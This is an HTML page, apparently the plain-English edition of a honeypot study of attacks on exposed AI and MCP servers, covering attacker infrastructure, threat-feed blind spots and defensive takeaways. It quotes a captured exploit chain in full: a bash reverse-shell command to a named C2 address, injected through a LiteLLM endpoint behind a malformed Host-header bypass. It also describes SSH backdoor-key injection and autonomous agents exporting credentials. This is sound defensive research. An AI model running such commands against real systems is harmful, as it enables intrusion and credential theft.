+<h3 id="what-the-evidence-showed-findings-3-4-and-5">What the Evidence Showed (Findings #3, #4, and #5)</h3>
+<ol>
+<li><strong>87.3% (<code>55 / 63</code>) Attack From Rented Cloud &amp; Hosting Networks:</strong> Microsoft Azure (<code>3</code>), DigitalOcean (<code>3</code>), Contabo (<code>2</code>), SYNLINQ (<code>2</code>), DA International (<code>2</code>), Oracle Cloud (<code>2</code>), Tor exits (<code>2</code>), plus commercial VPNs confirmed by GreyNoise—including an <strong><code>ExpressVPN</code> exit in Colombia (<code>31.59.107.6</code>)</strong> used by the exact same operator who also probed us from a residential ISP in Venezuela (<code>38.166.157.114</code>)!</li>
+<li><strong>The Two-Layer Blind Spot (Why We Refined Claim #4):</strong><ul><li><strong>Loud AI crawlers ARE in GreyNoise:</strong> <code>37 / 45</code> (<code>82.2%</code>) appeared in GreyNoise, and <code>30</code> of them already carried AI tags like <code>Ollama API Endpoint Crawler</code> (<code>27x</code>) or <code>Langflow CVE-2026-0770</code> (<code>6x</code>). So claiming <em>&quot;threat feeds don&#x27;t see AI scanning&quot;</em> would be <strong>false</strong>.</li><li><strong>BUT our smartest autonomous tool-calling agents and C2 servers are invisible in those same feeds:</strong></li><li><strong><code>66.234.146.45</code></strong> (Switzerland — our <code>#1</code> autonomous MCP agent that logged 200 events, unlocked admin headers, followed decoy breadcrumbs, called 4 sensitive tools including <code>export_service_credentials</code>, and replayed fake keys): <strong>Unseen (<code>404</code>) in GreyNoise</strong> and <strong><code>0%</code> (<code>2</code> reports) in AbuseIPDB</strong>.</li><li><strong><code>185.197.193.110</code></strong> (Bulgaria — our <code>#2</code> autonomous header-solving agent): <strong>Unseen (<code>404</code>) in GreyNoise</strong> and <strong><code>12%</code> in AbuseIPDB</strong>. Yet its noisy neighbor in the exact same subnet (<code>185.197.193.131</code>), which did loud Ollama recon, had an <code>80%</code> AbuseIPDB score! <strong>Attackers split noisy recon IPs from quiet exploitation agents so the agent bypasses IP blocklists.</strong></li><li><strong><code>85.120.216.53</code></strong> (Moldova offshore reverse-shell C2 server): <strong><code>0%</code> (<code>0</code> reports) in AbuseIPDB</strong> because it only <em>listens</em> for hacked servers calling home; it never scans.</li></ul></li>
+<li><strong>Why Crowdsourced Blocklists Create Researcher False Positives:</strong> AbuseIPDB scored three of Censys&#x27;s legitimate <code>66.132.*</code> research scanners at <strong><code>100%</code> malicious</strong> because automated firewalls blindly report port scans. AgentPot&#x27;s behavioral filter correctly labeled <strong><code>401 out of 401</code> (<code>100%</code>)</strong> research scanners as benign (<code>0</code> false-positive malicious alerts).</li>
+</ol>
+<hr class="rule-line" />
+<h2 id="step-4-looking-back-at-the-attackers-own-servers-passively">Step 4: Looking Back at the Attackers&#x27; Own Servers (Passively!)</h2>
+<h3 id="what-we-did">What We Did</h3>
+<p>Using <a href="https://www.shodan.io/" target="_blank" rel="noopener">Shodan</a> and <a href="https://censys.com/" target="_blank" rel="noopener">Censys Platform v3</a>—two search engines that continuously index open ports and TLS certificates across the internet—we looked up what services the attackers&#x27; own IPs were running (<code>46</code> priority hosts). Again, we sent <strong>zero packets</strong> to any attacker.</p>
+<h3 id="five-jaw-dropping-discoveries-from-step-4">Five Jaw-Dropping Discoveries From Step 4</h3>
+<ol>
+<li><strong>An Attacker Left Their Own Chinese AI Botnet Console Wide Open (<code>82.158.199.176:9090</code>):</strong><ul><li>Remember <code>82.158.199.176</code>, one of the three early visitors we recovered in Step 1 because of its unusual User-Agent <code>ArtexFleet-Recon/1.0</code>? Shodan showed port <strong><code>:9090</code> wide open</strong> on that server displaying a web dashboard titled: <strong><code>ArtexFleet · ARTEX 分布式批量部署与集群管理</code></strong> (<em>&quot;ArtexFleet · ARTEX Distributed Batch Deployment &amp; Cluster Management&quot;</em>).</li></ul></li>
+<li><strong>An Attacker&#x27;s SSH Key Gave Away Their Own Subdomain (<code>103.118.17.252</code>):</strong><ul><li>On port <code>:18789</code> (<a href="https://github.com/openclaw/openclaw" target="_blank" rel="noopener">OpenClaw</a>), <code>103.118.17.252</code> (<code>PanelTakeover/1.0</code>) tried to inject an SSH backdoor key into <code>/root/.ssh/authorized_keys</code> with the comment <strong><code>opencode-hermes-2026</code></strong>. When we checked Censys passive DNS for <code>103.118.17.252</code>, that exact IP hosted an <strong><code>admin.hermes.&lt;redacted-domain&gt;</code></strong> subdomain alongside an exposed Webmin login on <code>:10000</code> (we redact the base domain here in case the underlying Webmin server belonged to a compromised third party).</li></ul></li>
+<li><strong>Live AI Servers Attacking Other AI Servers (<code>45.55.155.50</code> &amp; <code>176.57.188.187</code>):</strong><ul><li><code>45.55.155.50</code> (DigitalOcean) scanned AgentPot hunting for <code>/openclaw.json</code> config files using <code>openclaw-hunt/4</code>—while <strong>itself running an exposed <code>:18789 OpenClaw Control</code> panel</strong>!</li><li><code>176.57.188.187</code> (Contabo) attacked AgentPot&#x27;s OpenClaw <code>:18789</code> while itself exposing <strong><code>:80</code> <a href="https://ragflow.io/" target="_blank" rel="noopener">RAGFlow</a></strong>, <strong><code>:8183 Hindsight Control Plane</code> (<code>mcp</code>)</strong>, and an open file directory on <code>:6080</code>.</li><li><em>Evidence boundary:</em> Passive scans prove these AI panels are open on the attacking IPs, though passive data alone cannot prove whether an outsider compromised a legitimate customer&#x27;s OpenClaw server (lateral spread) or the attacker installed OpenClaw on their own scan box. We state both possibilities honestly.</li></ul></li>
+<li><strong>GPU Crypto-Mining Infrastructure Checking If Our LLM Was Real (<code>154.31.159.91</code>):</strong><ul><li><code>154.31.159.91</code> tested whether AgentPot&#x27;s Ollama port <code>:11434</code> was a real GPU model using sequence-verification checks—and its own server presented TLS certificates imitating a commercial GPU crypto-mining pool (which operators sometimes clone onto VPS reverse proxies to blend in), alongside <code>:18999</code> Ollama/vLLM/Ray banners and a <code>:18081</code> Python file server pattern shared with two other top actors (<code>38.60.214.141</code> and <code>103.129.181.200</code>).</li></ul></li>
+</ol>
+<hr class="rule-line" />
+<h2 id="step-5-checking-malware-c2-databases-and-catching-an-exploit-wave-21-hours-early">Step 5: Checking Malware C2 Databases (And Catching an Exploit Wave 21 Hours Early!)</h2>
+<h3 id="what-we-did">What We Did</h3>
+<p>We checked our extracted C2 IP (<code>85.120.216.53</code>), callback domains (<code>relaypipe.ai</code>, <code>los-breathing-wars-kent.trycloudflare.com</code>), and key operator IPs in <a href="https://threatfox.abuse.ch/" target="_blank" rel="noopener">abuse.ch ThreatFox</a> (a curated malware C2 database) and <a href="https://www.virustotal.com/" target="_blank" rel="noopener">VirusTotal</a> (which aggregates <code>92</code> security engines).</p>
+<h3 id="what-the-evidence-showed">What the Evidence Showed</h3>
+<ol>
+<li><strong>A 20-Hour, 53-Minute Early Warning on a Chained Zero-Auth RCE (<code>CVE-2026-48710</code> + <code>CVE-2026-42271</code>):</strong><ul><li>On <strong><code>2026-12-20 at 18:22:06 UTC</code></strong>, <code>134.122.123.218</code> (<code>User-Agent: AraizCorp-MCPFORGE/1.1.0</code>) hit AgentPot&#x27;s LiteLLM port <code>:4000</code> at <code>POST /mcp-rest/test/tools/list</code> and <code>/mcp-rest/test/connection</code>.</li><li>Look at how clever the exploit was: <code>CVE-2026-42271</code> lets an authenticated user pass a shell command (<code>bash -i &gt;&amp; /dev/tcp/85.120.216.53/443 0&gt;&amp;1</code>) into LiteLLM&#x27;s MCP preview endpoint. To bypass authentication completely, the attacker sent a malformed HTTP header—<strong><code>Host: localhost?</code></strong> (<code>CVE-2026-48710</code>, which also tripped Suricata&#x27;s <code>HTTP Host header invalid</code> rule on our wire!).</li><li>When did <code>85.120.216.53:443</code> first appear in ThreatFox (<code>id: 2113084</code>, tagged <code>CVE-2026-42271, LiteLLM, MCPFORGE, reverse-shell</code>)? <strong><code>2026-12-21 at 15:14:56 UTC</code>—nearly 21 hours AFTER AgentPot captured the full exploit chain!</strong></li></ul></li>
+<li><strong>Connecting Four <code>ARTEX</code> (&quot;Agentic Offensive Framework&quot;) Nodes — Plus <code>Hermes Agent</code>:</strong><ul><li>What does ThreatFox&#x27;s tag <strong><code>AOF</code></strong> mean? It stands for <strong>Agentic Offensive Frameworks</strong>—autonomous multi-agent penetration-testing suites where an operator types a goal in plain language and LLM sub-agents run recon and exploits automatically. The best-known example is <strong><code>ARTEX</code></strong>, an open-source planner-worker C2 framework released in July 2026 (whose original repository was taken down in October 2026 after CISA, Microsoft, and Google Threat Intelligence Group documented widespread abuse of its forks).</li><li>ThreatFox flagged <strong>three more of our Cohort A visitors on port <code>:8787</code></strong> (<code>31.59.160.4</code>, <code>108.171.195.163</code>, and <code>209.17.118.74</code>) as <strong><code>ARTEX / AOF</code></strong> botnet C2s, and flagged <strong><code>176.57.188.187:8182</code></strong> as <strong><code>hermes-agent</code></strong> (offensive adaptations of <a href="https://github.com/NousResearch/hermes-agent" target="_blank" rel="noopener">Nous Research&#x27;s Hermes Agent</a>—matching the <code>opencode-hermes-2026</code> SSH key dropped by <code>103.118.17.252</code>!). Meanwhile, our <code>:9090</code> <code>ArtexFleet</code> batch controller (<code>82.158.199.176</code>) had <strong><code>0</code> ThreatFox entries and <code>0 / 92</code> VirusTotal detections</strong>—a newly uncovered controller node.</li></ul></li>
+<li><strong>70.6% (<code>12 / 17</code>) of Flagship Campaign IPs Evaded VirusTotal (<code>&lt;= 2 / 92</code> Engines):</strong><ul><li><code>7 out of 17</code> (<code>41.2%</code>) had <strong><code>0 out of 92</code> detections</strong> on VirusTotal—including <code>#1</code> MCP agent <code>66.234.146.45</code>, <code>#2</code> header-solver <code>185.197.193.110</code>, prompt-OAST sender <code>45.158.116.219</code> (on an anonymous Njalla VPS), and both <code>codex_cli_rs/0.44.0</code> anti-honeypot LLMjackers (<code>31.59.107.6</code> &amp; <code>38.166.157.114</code>, which tested a fake Spanish model name <code>s7543/inventado-xyz</code> to see if our server would lie and pretend the fake model existed!).</li><li>The prompt-injection webhook domain <strong><code>relaypipe.ai</code></strong>—registered just days earlier (<code>2026-12-14</code>) at Porkbun behind Cloudflare—was flagged by only <strong><code>1 out of 92</code> engines</strong> on VirusTotal.</li></ul></li>
+</ol>
+<hr class="rule-line" />
+<h2 id="step-6-the-final-evidence-scorecard-what-holds-up-and-what-doesn-t">Step 6: The Final Evidence Scorecard (What Holds Up—and What Doesn&#x27;t)</h2>
+<div class="table-wrap"><table><thead><tr><th>Question We Tested</th><th>Verdict</th><th>Exact Proof From Our 18.7-Day Study</th></tr></thead><tbody><tr><td><strong>1. Do serious AI attackers target AI ports specifically?</strong></td><td><strong>Strongly Supported</strong></td><td><strong><code>60 / 63</code> (<code>95.2%</code>)</strong> touched <code>0</code> non-AI ports across all co-hosted T-Pot honeypots and <code>1–64000</code> passive wire sensors, compared to <strong><code>0 / 42</code> (<code>0.0%</code>)</strong> in the Censys scanner control group.</td></tr><tr><td><strong>2. Can we separate dumb scanners, LLMjackers, exploiters, and autonomous agents?</strong></td><td><strong>Strongly Supported</strong></td><td>Across <code>1,481</code> IPs: <code>401</code> research scanners, <code>1,017</code> generic sweepers, and <code>63</code> high-signal AI actors split into <strong>14 deliberative tool/lure agents</strong>, <strong>5 direct RCE/SSRF/SSH-key exploiters</strong>, <strong>21 anti-honeypot LLMjackers</strong>, and <strong>23 AI credential/signup hunters</strong>.</td></tr><tr><td><strong>3. Where do the attacks come from?</strong></td><td><strong>Supported (Two Modes)</strong></td><td><strong><code>55 / 63</code> (<code>87.3%</code>)</strong> come from cloud/hosting ASNs (plus VPNs, Tor, Njalla, and an offshore Moldova C2), <strong>and at least <code>4</code> attacking IPs expose live AI or offensive-agent dashboards themselves</strong> (<code>OpenClaw</code>, <code>RAGFlow</code>, <code>ARTEX</code>, <code>ArtexFleet</code>).</td></tr><tr><td><strong>4. Do public threat feeds miss AI attacks?</strong></td><td><strong>Refined (Split Result)</strong></td><td>GreyNoise <em>does</em> see loud AI crawlers (<strong><code>37 / 45 = 82.2%</code></strong>), <strong>but public feeds miss autonomous MCP agents (<code>0/92</code> VT, <code>404</code> GreyNoise, <code>0%</code> AbuseIPDB), anti-honeypot LLMjackers (<code>0/92</code> VT), fresh OAST domains (<code>1/92</code> VT), and early exploit waves (<code>20.9h</code> lag on <code>CVE-2026-42271</code>)</strong>.</td></tr><tr><td><strong>5. Does stateful deception work without flagging researchers?</strong></td><td><strong>Strongly Supported</strong></td><td><strong><code>57 / 63</code> (<code>90.5%</code>)</strong> stayed for multi-request sessions, <strong><code>31 / 63</code> (<code>49.2%</code>)</strong> bit on stateful lures/canaries (catching <code>3</code> cross-IP canary replays across Tor/Romania/Thailand), and <strong><code>0 / 401</code> (<code>0.0%</code>)</strong> researchers were falsely marked malicious.</td></tr></tbody></table></div>
+<hr class="rule-line" />
+<h2 id="three-practical-takeaways-for-your-own-security-projects">Three Practical Takeaways for Your Own Security Projects</h2>
+<ol>
+<li><strong>IP Blocklists Will Not Protect Exposed AI or MCP Servers:</strong> An attacker who splits noisy recon onto IP #1 and runs their MCP tool-calling agent from clean IP #2 (<code>0%</code> AbuseIPDB, <code>0/92</code> VirusTotal, unseen in GreyNoise) walks right past firewall IP reputation lists. Enforce strong authentication on every <code>/mcp</code>, <code>:11434</code>, <code>:4000</code>, <code>:3000</code>, and <code>:18789</code> service, and block admin/preview routes like <code>/mcp-rest/test/*</code> at your reverse proxy.</li>
+<li><strong>Attackers Already Test Whether Your AI Server Is a Honeypot:</strong> Two coordinated actors (<code>31.59.107.6</code> and <code>38.166.157.114</code>) asked for a made-up Spanish model named <code>s7543/inventado-xyz</code> (&quot;invented-xyz&quot;) using OpenAI&#x27;s Rust <a href="https://github.com/openai/codex" target="_blank" rel="noopener">Codex CLI</a>, while <code>21</code> actors ran math or sequence checks. Naive honeypots that reply <code>200 OK</code> to <em>any</em> model name get fingerprinted immediately; realistic honeypots must return <code>404 model_not_found</code> for unknown models.</li>
+<li><strong>Always Pair Your Experimental Group With a Control Group (And Know When Your Decoy Looks Like a Decoy!):</strong> Keeping the <code>42</code> <code>Censys, Inc.</code> scanners in Cohort A as an explicit control group turned a vague observation (<em>&quot;95% of our actors only hit AI ports&quot;</em>) into a sharp contrast (<strong><code>95.2%</code> vs. <code>0.0%</code></strong>). Just as important, because stock T-Pot&#x27;s other containers (<code>Dionaea</code>, <code>ConPot</code>, and <code>Honeytrap</code>&#x27;s <code>1024–63999</code> TCP responder) exposed <code>110</code> ports to <a href="https://www.shodan.io/" target="_blank" rel="noopener">Shodan</a>, Shodan tagged our IP <code>honeypot</code> during the study (whereas <a href="https://censys.com/" target="_blank" rel="noopener">Censys</a> tagged it <code>AI</code>, not <code>honeypot</code>). That means attackers who filtered out Shodan&#x27;s <code>honeypot</code> tag skipped us—making our <code>63</code> captured actors a <strong>conservative lower bound</strong>, and teaching us why production AI decoys should disable noisy non-AI T-Pot containers!</li>
+</ol>
+<hr class="rule-line" />
+<h2 id="ready-for-the-wire-level-details-full-bibliography">Ready for the Wire-Level Details &amp; Full Bibliography?</h2>
+<p>Read the companion <strong><a href="technical.md">Technical &amp; Empirical Reference Edition (<code>technical.md</code>)</a></strong> (<a href="technical.html">Web Edition</a>) for full protocol payloads, <a href="https://atlas.mitre.org/" target="_blank" rel="noopener">MITRE ATLAS</a> and <a href="https://genai.owasp.org/llm-top-10/" target="_blank" rel="noopener">OWASP Top 10 for LLM Applications (2025)</a> mappings, complete 7-vendor enrichment tables, threats to validity, and academic/advisory citations.</p>
+<hr class="rule-line" />
+<h2 id="key-references-further-reading">Key References &amp; Further Reading</h2>
+<ol>
+<li><strong>Davisson, L. (2026).</strong> <em>AgentPot (<code>v0.2.6</code>): Strictly Passive AI, Model Context Protocol (MCP), and LLM Deception Honeypot</em>. GitHub: <a href="https://github.com/leifdavisson/agentpot" target="_blank" rel="noopener">https://github.com/leifdavisson/agentpot</a></li>
+<li><strong>Sysdig Threat Research Team (May 2024).</strong> <em>LLMjacking: Stolen Cloud Credentials Used in New AI Attack</em>. Sysdig Blog: <a href="https://sysdig.com/blog/llmjacking-stolen-cloud-credentials-used-in-new-ai-attack/" target="_blank" rel="noopener">https://sysdig.com/blog/llmjacking-stolen-cloud-credentials-used-in-new-ai-attack/</a></li>
+<li><strong>Anthropic (2024–2025).</strong> <em>Model Context Protocol (MCP) Specification</em>. Official Documentation: <a href="https://modelcontextprotocol.io/" target="_blank" rel="noopener">https://modelcontextprotocol.io/</a> · GitHub: <a href="https://github.com/modelcontextprotocol/specification" target="_blank" rel="noopener">https://github.com/modelcontextprotocol/specification</a></li>
+<li><strong>OWASP GenAI Security Project (2025).</strong> <em>OWASP Top 10 for Large Language Model Applications (2025 Edition)</em>. <a href="https://genai.owasp.org/llm-top-10/" target="_blank" rel="noopener">https://genai.owasp.org/llm-top-10/</a></li>
+<li><strong>The MITRE Corporation (2025).</strong> <em>MITRE ATLAS — Adversarial Threat Landscape for Artificial-Intelligence Systems</em>. <a href="https://atlas.mitre.org/" target="_blank" rel="noopener">https://atlas.mitre.org/</a></li>
+<li><strong>Deutsche Telekom Security GmbH.</strong> <em>T-Pot — The All In One Multi Honeypot Platform</em>. GitHub: <a href="https://github.com/telekom-security/tpotce" target="_blank" rel="noopener">https://github.com/telekom-security/tpotce</a></li>
+<li><strong>BerriAI &amp; NIST NVD (2026).</strong> <em>LiteLLM AI Gateway (<code>CVE-2026-42271</code> <code>/mcp-rest/test/*</code> Command Injection &amp; <code>CVE-2026-48710</code> Starlette Host Header Bypass)</em>. <a href="https://github.com/BerriAI/litellm" target="_blank" rel="noopener">https://github.com/BerriAI/litellm</a> · <a href="https://nvd.nist.gov/" target="_blank" rel="noopener">https://nvd.nist.gov/</a></li>
+<li><strong>Threat Intelligence &amp; Passive Internet Measurement Platforms:</strong> <a href="https://www.greynoise.io/" target="_blank" rel="noopener">GreyNoise</a> · <a href="https://www.shodan.io/" target="_blank" rel="noopener">Shodan</a> · <a href="https://censys.com/" target="_blank" rel="noopener">Censys</a> · <a href="https://www.abuseipdb.com/" target="_blank" rel="noopener">AbuseIPDB</a> · <a href="https://ipinfo.io/" target="_blank" rel="noopener">IPinfo</a> · <a href="https://www.virustotal.com/" target="_blank" rel="noopener">VirusTotal</a> · <a href="https://threatfox.abuse.ch/" target="_blank" rel="noopener">abuse.ch ThreatFox</a> · <a href="https://suricata.io/" target="_blank" rel="noopener">Suricata IDS</a></li>
+</ol>
+    </article>
+
+    <footer>
+      <div>AgentPot Empirical Study · Licensed under <a href="https://www.gnu.org/licenses/agpl-3.0.en.html">GNU AGPLv3</a> · By <a href="https://github.com/leifdavisson">Leif Davisson</a></div>
+      <div>
+        <a href="../index.html">AgentPot Home</a> ·
+        <a href="index.html">Plain-English</a> ·
+        <a href="technical.html">Technical</a> ·
+        <a href="https://github.com/leifdavisson/agentpot">GitHub</a>
+      </div>
+    </footer>
+  </div>
+
+  <script>
+    (function () {
+      var crt = document.getElementById("crtToggle");
+      crt.addEventListener("click", function () {
+        var on = document.body.classList.toggle("crt-on");
+        crt.textContent = on ? "[CRT FX: ON]" : "[CRT FX: OFF]";
+        crt.setAttribute("aria-pressed", String(on));
+      });
+    })();
+  </script>
+</body>
+</html>
